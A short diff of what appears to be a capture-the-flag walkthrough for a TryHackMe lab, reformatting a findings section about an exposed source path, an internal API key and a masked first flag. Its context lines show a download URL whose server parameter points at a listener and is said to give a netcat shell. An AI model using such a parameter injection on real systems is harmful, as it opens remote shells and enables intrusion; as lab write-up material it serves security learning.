@@ -79,8 +79,10 @@ http://10.48.177.46/download?server=192.168.128.231:1234&id=75482342
 > When you run this perameter on url you will get access shell in netcat and also saw first flag
 
 **Key Findings from Traceback:**
-*The source code path and structure of the application are exposed.
-* An **API Key** for communicating with the internal storage service, as well as **Flag 1**, are discovered.
+
+The source code path and structure of the application are exposed.
+
+An **API Key** for communicating with the internal storage service, as well as **Flag 1**, are discovered.
 
 > **Flag 1:** `THM{**************}`
 ---
